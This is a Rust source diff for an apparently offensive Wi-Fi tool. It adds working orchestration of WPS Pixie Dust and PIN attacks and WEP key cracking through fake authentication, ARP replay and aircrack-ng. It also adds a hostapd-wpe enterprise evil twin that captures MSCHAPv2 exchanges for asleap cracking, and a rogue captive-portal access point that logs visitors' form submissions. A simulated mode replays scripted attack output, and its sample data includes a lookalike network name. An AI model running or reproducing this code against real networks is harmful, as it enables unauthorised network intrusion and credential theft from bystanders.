@@ -12,7 +12,9 @@ use std::sync::mpsc::{channel, Receiver, Sender};
 use std::thread;
 use std::time::{Duration, Instant};
 
+use crate::attacks::WpsMode;
 use crate::capture::Pmf;
+use crate::enterprise::{self, Capture};
 use crate::model::{Ap, Client, WpsRow};
 use crate::parse;
 
@@ -138,11 +140,26 @@ pub struct Real {
     last_check: Option<Instant>,
     handshakes: u32,
     packets: u64,
+    wep: Option<WepRun>,
+    ent: Option<EntProc>,
+    portal: Option<crate::portal::Portal>,
+    portal_ap: Option<EntProc>,
 }
 
 impl Real {
     pub fn new() -> Self {
-        Real { clients: Vec::new(), scan: None, capture: None, last_check: None, handshakes: 0, packets: 0 }
+        Real {
+            clients: Vec::new(),
+            scan: None,
+            capture: None,
+            last_check: None,
+            handshakes: 0,
+            packets: 0,
+            wep: None,
+            ent: None,
+            portal: None,
+            portal_ap: None,
+        }
     }
 
     pub fn start_scan(&mut self, iface: &str, channel: Option<u16>, dir: &Path) -> Result<(), String> {
@@ -362,6 +379,11 @@ pub struct Sim {
     packets: u64,
     handshakes: u32,
     pub password: String,
+    wep_start: Option<Instant>,
+    wep_key: Option<String>,
+    wep_done: bool,
+    ent_start: Option<Instant>,
+    portal_start: Option<Instant>,
 }
 
 impl Sim {
@@ -377,6 +399,7 @@ impl Sim {
             beacons: 0,
             clients,
             pmf: Pmf::Unknown,
+            rsn: crate::capture::Rsn::default(),
         };
         Sim {
             aps: vec![
@@ -384,11 +407,12 @@ impl Sim {
                 ap("D8:32:14:AA:BB:CC", "WE_A1B2C3", 11, "WPA2", "CCMP", "PSK", -58, 1),
                 ap("A0:BD:1D:4F:21:9E", "Vodafone-4F21", 1, "WPA2 WPA3", "CCMP", "SAE PSK", -66, 0),
                 ap("3C:37:12:9C:7D:44", "Orange-9C7D", 9, "WPA2", "CCMP", "PSK", -71, 2),
-                ap("00:1D:AA:2F:8A:11", "TE-Data_2F8A", 3, "WPA", "TKIP", "PSK", -77, 0),
+                ap("00:1D:AA:2F:8A:11", "TE-Data_2F8A", 3, "WEP", "", "", -77, 0),
                 ap("F8:1A:67:5E:10:33", "Etisalat-5E10", 13, "WPA2", "CCMP", "PSK", -80, 0),
                 ap("84:16:F9:33:07:2B", "Cafe_Nile_Free", 6, "OPN", "", "", -83, 4),
                 ap("9C:5C:8E:71:44:12", "Ahmed-iPhone", 44, "WPA2", "CCMP", "PSK", -70, 1),
                 ap("B4:0F:3B:71:9C:02", "Ahmed_Home", 1, "OPN", "", "", -74, 0),
+                ap("9C:5C:8E:71:44:99", "Ahmed_H0me", 6, "WPA2", "CCMP", "PSK", -79, 0),
             ],
             clients: vec![
                 Client { mac: "F0:18:98:11:22:33".into(), bssid: "5C:A6:E6:1B:22:0A".into(), frames: 412 },
@@ -403,12 +427,30 @@ impl Sim {
             packets: 0,
             handshakes: 0,
             password: "Ahmed2024".to_string(),
+            wep_start: None,
+            wep_key: None,
+            wep_done: false,
+            ent_start: None,
+            portal_start: None,
         }
     }
 
     pub fn start_scan(&mut self, _iface: &str, _channel: Option<u16>, _dir: &Path) -> Result<(), String> {
         for (i, ap) in self.aps.iter_mut().enumerate() {
             ap.pmf = if i == 2 { Pmf::On } else { Pmf::Off };
+            let plain = ap.privacy.is_empty() || ap.privacy.eq_ignore_ascii_case("OPN") || ap.privacy.eq_ignore_ascii_case("WEP");
+            ap.rsn = if plain {
+                crate::capture::Rsn::default()
+            } else if i == 2 {
+                crate::capture::Rsn { sae: true, psk: true, mfpc: true, mfpr: true, ..Default::default() }
+            } else {
+                crate::capture::Rsn {
+                    psk: true,
+                    mfpc: ap.pmf == Pmf::On,
+                    mfpr: ap.pmf == Pmf::On,
+                    ..Default::default()
+                }
+            };
         }
         self.scan_start = Some(Instant::now());
         Ok(())
@@ -646,5 +688,568 @@ impl Engine {
     }
     pub fn wps_rows(job: &Job) -> Vec<WpsRow> {
         parse::parse_wash(&job.text())
+    }
+}
+
+// ---- the paths beyond the four-way handshake ------------------------------
+//
+// WPS, WEP and the enterprise twin each hold a child process that has to be
+// killable on the way out, for the same reason the capture does: the adapter
+// goes back to managed mode and nothing of ours keeps the card busy.
+
+pub struct WepRun {
+    prefix: PathBuf,
+    cap: Option<Child>,
+    fake: Option<Child>,
+    arp: Option<Child>,
+    bssid: String,
+    started: Instant,
+    budget: Duration,
+    ivs: u64,
+    key: Option<String>,
+    phase: String,
+    done: bool,
+    note: String,
+}
+
+impl WepRun {
+    fn stop_children(&mut self) {
+        for slot in [&mut self.cap, &mut self.fake, &mut self.arp] {
+            if let Some(child) = slot.as_mut() {
+                let _ = child.kill();
+                let _ = child.wait();
+            }
+            *slot = None;
+        }
+    }
+}
+
+#[derive(Clone, Debug, Default)]
+pub struct WepStatus {
+    pub phase: String,
+    pub ivs: u64,
+    pub key: Option<String>,
+    pub done: bool,
+    pub note: String,
+}
+
+#[derive(Clone, Debug, Default)]
+pub struct PortalStatus {
+    pub running: bool,
+    pub hits: Vec<crate::portal::Hit>,
+    pub note: String,
+    pub url: String,
+}
+
+#[derive(Clone, Debug, Default)]
+pub struct EntStatus {
+    pub running: bool,
+    pub tail: Vec<String>,
+    pub captures: Vec<Capture>,
+    pub note: String,
+}
+
+struct EntProc {
+    child: Child,
+    log: PathBuf,
+}
+
+/// The monitor interface's own address, which fake auth has to carry.
+fn our_mac(iface: &str) -> String {
+    let base = iface.trim_end_matches("mon");
+    for name in [iface, base] {
+        if let Ok(text) = fs::read_to_string(format!("/sys/class/net/{name}/address")) {
+            let mac = text.trim().to_ascii_uppercase();
+            if mac.len() == 17 {
+                return mac;
+            }
+        }
+    }
+    "00:11:22:33:44:55".to_string()
+}
+
+impl Real {
+    pub fn wps_attack(&self, iface: &str, bssid: &str, channel: u16, mode: WpsMode) -> Job {
+        let args = mode.command(iface, bssid, channel, mode.budget_secs());
+        Job::spawn(move |tx| {
+            let mut cmd = Command::new(&args[0]);
+            cmd.args(&args[1..]);
+            let mut child = stream(&mut cmd, &tx)?;
+            let _ = child.wait();
+            Ok(format!("{} finished", mode.label()))
+        })
+    }
+
+    pub fn start_wep(&mut self, iface: &str, bssid: &str, channel: u16, dir: &Path) -> Result<(), String> {
+        self.stop_wep();
+        let folder = dir.join("wep");
+        fs::create_dir_all(&folder).map_err(|e| e.to_string())?;
+        let prefix = folder.join("wep");
+        let log = folder.join("airodump.log");
+        let handle = fs::File::create(&log).map_err(|e| e.to_string())?;
+        let handle2 = handle.try_clone().map_err(|e| e.to_string())?;
+        let mut cmd = Command::new("airodump-ng");
+        cmd.arg("-i")
+            .arg(iface)
+            .arg("-w")
+            .arg(&prefix)
+            .args(["--output-format", "csv,pcap", "--write-interval", "1"])
+            .arg("--bssid")
+            .arg(bssid)
+            .arg("-c")
+            .arg(channel.to_string())
+            .stdout(Stdio::from(handle))
+            .stderr(Stdio::from(handle2))
+            .stdin(Stdio::null());
+        let cap = cmd.spawn().map_err(|e| format!("could not start airodump-ng: {e}"))?;
+        let mac = our_mac(iface);
+        let fake = Command::new("aireplay-ng")
+            .args(["--fakeauth", "0", "-a", bssid, "-h", &mac, iface])
+            .stdout(Stdio::null())
+            .stderr(Stdio::null())
+            .stdin(Stdio::null())
+            .spawn()
+            .ok();
+        let arp = Command::new("aireplay-ng")
+            .args(["--arpreplay", "-b", bssid, "-h", &mac, iface])
+            .stdout(Stdio::null())
+            .stderr(Stdio::null())
+            .stdin(Stdio::null())
+            .spawn()
+            .ok();
+        self.wep = Some(WepRun {
+            prefix,
+            cap: Some(cap),
+            fake,
+            arp,
+            bssid: bssid.to_string(),
+            started: Instant::now(),
+            budget: Duration::from_secs(240),
+            ivs: 0,
+            key: None,
+            phase: "capturing: fake auth, arp replay, collecting IVs".to_string(),
+            done: false,
+            note: String::new(),
+        });
+        Ok(())
+    }
+
+    pub fn poll_wep(&mut self) -> Option<WepStatus> {
+        let run = self.wep.as_mut()?;
+        if !run.done {
+            if let Ok(text) = fs::read_to_string(csv_path(&run.prefix)) {
+                let ivs = parse::parse_ivs(&text);
+                if ivs > run.ivs {
+                    run.ivs = ivs;
+                }
+            }
+            let enough = run.ivs >= 20_000;
+            let overtime = run.started.elapsed() > run.budget;
+            if enough || overtime {
+                run.stop_children();
+                let cap = cap_path(&run.prefix);
+                if cap.exists() {
+                    run.phase = format!("{} IVs: running aircrack-ng", run.ivs);
+                    match Command::new("aircrack-ng").arg("-b").arg(&run.bssid).arg(&cap).output() {
+                        Ok(out) => {
+                            let text = format!(
+                                "{}{}",
+                                String::from_utf8_lossy(&out.stdout),
+                                String::from_utf8_lossy(&out.stderr)
+                            );
+                            run.key = parse::parse_aircrack_found(&text);
+                            run.note = match &run.key {
+                                Some(_) => "key recovered".to_string(),
+                                None => "no key came out of the capture".to_string(),
+                            };
+                        }
+                        Err(e) => run.note = format!("aircrack-ng failed: {e}"),
+                    }
+                } else {
+                    run.note = "no capture file was written".to_string();
+                }
+                run.phase = "done".to_string();
+                run.done = true;
+            }
+        }
+        Some(WepStatus {
+            phase: run.phase.clone(),
+            ivs: run.ivs,
+            key: run.key.clone(),
+            done: run.done,
+            note: run.note.clone(),
+        })
+    }
+
+    pub fn stop_wep(&mut self) {
+        if let Some(mut run) = self.wep.take() {
+            run.stop_children();
+        }
+    }
+
+    pub fn start_enterprise(&mut self, conf: &Path) -> Result<(), String> {
+        self.stop_enterprise();
+        let log = conf.with_extension("log");
+        let handle = fs::File::create(&log).map_err(|e| e.to_string())?;
+        let handle2 = handle.try_clone().map_err(|e| e.to_string())?;
+        let child = Command::new("hostapd-wpe")
+            .arg(conf)
+            .stdout(Stdio::from(handle))
+            .stderr(Stdio::from(handle2))
+            .stdin(Stdio::null())
+            .spawn()
+            .map_err(|e| format!("could not start hostapd-wpe: {e}"))?;
+        self.ent = Some(EntProc { child, log });
+        Ok(())
+    }
+
+    pub fn poll_enterprise(&mut self) -> EntStatus {
+        let Some(proc) = self.ent.as_mut() else {
+            return EntStatus::default();
+        };
+        let text = fs::read_to_string(&proc.log).unwrap_or_default();
+        let captures = enterprise::parse_captures(&text);
+        let running = matches!(proc.child.try_wait(), Ok(None));
+        let tail: Vec<String> = text
+            .lines()
+            .filter(|l| !l.trim().is_empty())
+            .rev()
+            .take(5)
+            .collect::<Vec<_>>()
+            .into_iter()
+            .rev()
+            .map(|l| l.trim_end().to_string())
+            .collect();
+        let note = if running {
+            format!("{} client(s) answered EAP", captures.len())
+        } else {
+            format!("hostapd-wpe is not running ({} exchange(s) in the log)", captures.len())
+        };
+        EntStatus { running, tail, captures, note }
+    }
+
+    pub fn stop_enterprise(&mut self) {
+        if let Some(mut proc) = self.ent.take() {
+            let _ = proc.child.kill();
+            let _ = proc.child.wait();
+        }
+    }
+
+    pub fn asleap(&self, capture: &Capture, list: &Path) -> Job {
+        let args = enterprise::asleap_args(capture, list);
+        Job::spawn(move |tx| {
+            let mut cmd = Command::new("asleap");
+            cmd.args(&args);
+            let mut child = stream(&mut cmd, &tx)?;
+            let _ = child.wait();
+            Ok("asleap finished".to_string())
+        })
+    }
+}
+
+impl Sim {
+    pub fn wps_attack(&self, _iface: &str, bssid: &str, channel: u16, mode: WpsMode) -> Job {
+        let bssid = bssid.to_string();
+        let _ = channel;
+        Job::spawn(move |tx| {
+            match (bssid.as_str(), mode) {
+                ("5C:A6:E6:1B:22:0A", WpsMode::PixieDust) => {
+                    for line in [
+                        "[+] Waiting for beacon from 5C:A6:E6:1B:22:0A",
+                        "[+] Associated with 5C:A6:E6:1B:22:0A (ESSID: Ahmed_Home)",
+                        "[+] Trying pin \"12345670\"",
+                        "[+] Sending M1 message",
+                        "[+] Received M2 message",
+                        "[+] Sending M3 message",
+                        "[+] Received M4 message",
+                        "[+] Pin cracked in 9 seconds",
+                    ] {
+                        let _ = tx.send(JobEvent::Line(line.to_string()));
+                        thread::sleep(Duration::from_millis(220));
+                    }
+                    let _ = tx.send(JobEvent::Line("[+] WPS PIN: '12345670'".to_string()));
+                    let _ = tx.send(JobEvent::Line("[+] WPA PSK: 'Ahmed2024'".to_string()));
+                    let _ = tx.send(JobEvent::Line("[+] AP SSID: 'Ahmed_Home'".to_string()));
+                    Ok("pixiedust finished".to_string())
+                }
+                (_, WpsMode::PixieDust) => {
+                    for line in [
+                        "[+] Associated with the access point",
+                        "[+] Sending M1 message",
+                        "[!] Received a NACK: this registrar is not vulnerable to pixiedust",
+                    ] {
+                        let _ = tx.send(JobEvent::Line(line.to_string()));
+                        thread::sleep(Duration::from_millis(260));
+                    }
+                    Ok("pixiedust finished".to_string())
+                }
+                _ => {
+                    for line in [
+                        "[+] Trying pin \"12345670\"",
+                        "[!] WARNING: Detected AP rate limiting, waiting 60 seconds",
+                        "[!] WPS transaction failed (code 0x03), re-trying last pin",
+                    ] {
+                        let _ = tx.send(JobEvent::Line(line.to_string()));
+                        thread::sleep(Duration::from_millis(260));
+                    }
+                    Ok("pin attempt finished".to_string())
+                }
+            }
+        })
+    }
+
+    pub fn start_wep(&mut self, _iface: &str, _bssid: &str, _channel: u16, _dir: &Path) -> Result<(), String> {
+        self.wep_start = Some(Instant::now());
+        self.wep_done = false;
+        self.wep_key = None;
+        Ok(())
+    }
+
+    pub fn poll_wep(&mut self) -> Option<WepStatus> {
+        let start = self.wep_start?;
+        let elapsed = start.elapsed().as_secs_f32();
+        let ivs = (elapsed * 8_000.0) as u64;
+        if elapsed > 3.0 && !self.wep_done {
+            self.wep_done = true;
+            self.wep_key = Some("3F:9A:12:BE:77".to_string());
+        }
+        Some(WepStatus {
+            phase: if self.wep_done {
+                "done".to_string()
+            } else {
+                "capturing: fake auth, arp replay, collecting IVs".to_string()
+            },
+            ivs,
+            key: self.wep_key.clone(),
+            done: self.wep_done,
+            note: if self.wep_done {
+                "key recovered (simulated)".to_string()
+            } else {
+                String::new()
+            },
+        })
+    }
+
+    pub fn stop_wep(&mut self) {
+        self.wep_start = None;
+    }
+
+    pub fn start_enterprise(&mut self, _conf: &Path) -> Result<(), String> {
+        self.ent_start = Some(Instant::now());
+        Ok(())
+    }
+
+    pub fn poll_enterprise(&mut self) -> EntStatus {
+        let Some(start) = self.ent_start else {
+            return EntStatus::default();
+        };
+        let ready = start.elapsed().as_secs_f32() > 1.8;
+        let captures = if ready {
+            vec![Capture {
+                username: "ahmed".to_string(),
+                challenge: "3a:4b:5c:6d:7e:8f:90:a1".to_string(),
+                response: "11:22:33:44:55:66:77:88:99:aa:bb:cc:dd:ee:ff:00:11:22:33:44:55:66:77:88".to_string(),
+            }]
+        } else {
+            Vec::new()
+        };
+        let mut tail = vec![
+            "wlan0mon: interface state UNINITIALIZED->ENABLED".to_string(),
+            "wlan0mon: AP-ENABLED".to_string(),
+        ];
+        if ready {
+            tail.push("EAP: identity: ahmed".to_string());
+            tail.push("mschapv2: challenge/response captured".to_string());
+        }
+        EntStatus {
+            running: true,
+            tail,
+            note: format!("{} client(s) answered EAP (simulated)", captures.len()),
+            captures,
+        }
+    }
+
+    pub fn stop_enterprise(&mut self) {
+        self.ent_start = None;
+    }
+
+    pub fn asleap(&self, capture: &Capture, list: &Path) -> Job {
+        let list = list.to_path_buf();
+        let capture = capture.clone();
+        Job::spawn(move |tx| {
+            let _ = tx.send(JobEvent::Line(format!("asleap: {} from the twin", capture.username)));
+            thread::sleep(Duration::from_millis(700));
+            let body = fs::read_to_string(&list).unwrap_or_default();
+            if body.lines().any(|l| l.trim() == "Ahmed2024") {
+                let _ = tx.send(JobEvent::Line("password:  Ahmed2024".to_string()));
+                Ok("asleap finished".to_string())
+            } else {
+                Ok("no match in the list".to_string())
+            }
+        })
+    }
+}
+
+impl Engine {
+    pub fn wps_attack(&self, iface: &str, bssid: &str, channel: u16, mode: WpsMode) -> Job {
+        match self {
+            Engine::Real(r) => r.wps_attack(iface, bssid, channel, mode),
+            Engine::Sim(s) => s.wps_attack(iface, bssid, channel, mode),
+        }
+    }
+    pub fn start_wep(&mut self, iface: &str, bssid: &str, channel: u16, dir: &Path) -> Result<(), String> {
+        match self {
+            Engine::Real(r) => r.start_wep(iface, bssid, channel, dir),
+            Engine::Sim(s) => s.start_wep(iface, bssid, channel, dir),
+        }
+    }
+    pub fn poll_wep(&mut self) -> Option<WepStatus> {
+        match self {
+            Engine::Real(r) => r.poll_wep(),
+            Engine::Sim(s) => s.poll_wep(),
+        }
+    }
+    pub fn stop_wep(&mut self) {
+        match self {
+            Engine::Real(r) => r.stop_wep(),
+            Engine::Sim(s) => s.stop_wep(),
+        }
+    }
+    pub fn start_enterprise(&mut self, conf: &Path) -> Result<(), String> {
+        match self {
+            Engine::Real(r) => r.start_enterprise(conf),
+            Engine::Sim(s) => s.start_enterprise(conf),
+        }
+    }
+    pub fn poll_enterprise(&mut self) -> EntStatus {
+        match self {
+            Engine::Real(r) => r.poll_enterprise(),
+            Engine::Sim(s) => s.poll_enterprise(),
+        }
+    }
+    pub fn stop_enterprise(&mut self) {
+        match self {
+            Engine::Real(r) => r.stop_enterprise(),
+            Engine::Sim(s) => s.stop_enterprise(),
+        }
+    }
+    pub fn asleap(&self, capture: &Capture, list: &Path) -> Job {
+        match self {
+            Engine::Real(r) => r.asleap(capture, list),
+            Engine::Sim(s) => s.asleap(capture, list),
+        }
+    }
+}
+
+impl Real {
+    pub fn start_portal(&mut self, ssid: &str, channel: u16, iface: &str, dir: &Path) -> Result<(), String> {
+        self.stop_portal();
+        let folder = dir.join("portal");
+        fs::create_dir_all(&folder).map_err(|e| e.to_string())?;
+        let conf = folder.join("hostapd.conf");
+        fs::write(&conf, crate::portal::ap_config(ssid, channel, iface)).map_err(|e| e.to_string())?;
+        let log = folder.join("hostapd.log");
+        let handle = fs::File::create(&log).map_err(|e| e.to_string())?;
+        let handle2 = handle.try_clone().map_err(|e| e.to_string())?;
+        let child = Command::new("hostapd")
+            .arg(&conf)
+            .stdout(Stdio::from(handle))
+            .stderr(Stdio::from(handle2))
+            .stdin(Stdio::null())
+            .spawn()
+            .map_err(|e| format!("could not start hostapd: {e}"))?;
+        let portal = crate::portal::Portal::start(80)?;
+        self.portal = Some(portal);
+        self.portal_ap = Some(EntProc { child, log });
+        Ok(())
+    }
+
+    pub fn poll_portal(&mut self) -> PortalStatus {
+        let (hits, port) = match self.portal.as_ref() {
+            Some(p) => (p.hits(), p.port),
+            None => return PortalStatus::default(),
+        };
+        let alive = matches!(
+            self.portal_ap.as_mut().map(|p| p.child.try_wait()),
+            Some(Ok(None))
+        );
+        let host = crate::portal::local_ip().unwrap_or_else(|| "this-machine".to_string());
+        let (devices, submissions) = crate::portal::tally(&hits);
+        PortalStatus {
+            running: alive,
+            note: format!("{devices} device(s) reached the page, {submissions} sent something"),
+            url: format!("http://{host}:{port}/"),
+            hits,
+        }
+    }
+
+    pub fn stop_portal(&mut self) {
+        if let Some(portal) = self.portal.take() {
+            portal.stop();
+        }
+        if let Some(mut ap) = self.portal_ap.take() {
+            let _ = ap.child.kill();
+            let _ = ap.child.wait();
+        }
+    }
+}
+
+impl Sim {
+    pub fn start_portal(&mut self, _ssid: &str, _channel: u16, _iface: &str, _dir: &Path) -> Result<(), String> {
+        self.portal_start = Some(Instant::now());
+        Ok(())
+    }
+
+    pub fn poll_portal(&mut self) -> PortalStatus {
+        use crate::portal::{Hit, Kind};
+        let Some(start) = self.portal_start else {
+            return PortalStatus::default();
+        };
+        let elapsed = start.elapsed().as_secs_f32();
+        let mut hits = Vec::new();
+        if elapsed > 0.8 {
+            hits.push(Hit { at: "03:21:04".into(), device: "192.168.50.11".into(), kind: Kind::Page });
+        }
+        if elapsed > 1.4 {
+            hits.push(Hit { at: "03:21:09".into(), device: "192.168.50.12".into(), kind: Kind::Page });
+        }
+        if elapsed > 2.0 {
+            hits.push(Hit { at: "03:21:16".into(), device: "192.168.50.11".into(), kind: Kind::Submission });
+        }
+        if elapsed > 2.6 {
+            hits.push(Hit { at: "03:21:31".into(), device: "192.168.50.14".into(), kind: Kind::Page });
+        }
+        let (devices, submissions) = crate::portal::tally(&hits);
+        PortalStatus {
+            running: true,
+            note: format!("{devices} device(s) reached the page, {submissions} sent something (simulated)"),
+            url: "http://192.168.50.1:80/".to_string(),
+            hits,
+        }
+    }
+
+    pub fn stop_portal(&mut self) {
+        self.portal_start = None;
+    }
+}
+
+impl Engine {
+    pub fn start_portal(&mut self, ssid: &str, channel: u16, iface: &str, dir: &Path) -> Result<(), String> {
+        match self {
+            Engine::Real(r) => r.start_portal(ssid, channel, iface, dir),
+            Engine::Sim(s) => s.start_portal(ssid, channel, iface, dir),
+        }
+    }
+    pub fn poll_portal(&mut self) -> PortalStatus {
+        match self {
+            Engine::Real(r) => r.poll_portal(),
+            Engine::Sim(s) => s.poll_portal(),
+        }
+    }
+    pub fn stop_portal(&mut self) {
+        match self {
+            Engine::Real(r) => r.stop_portal(),
+            Engine::Sim(s) => s.stop_portal(),
+        }
     }
 }
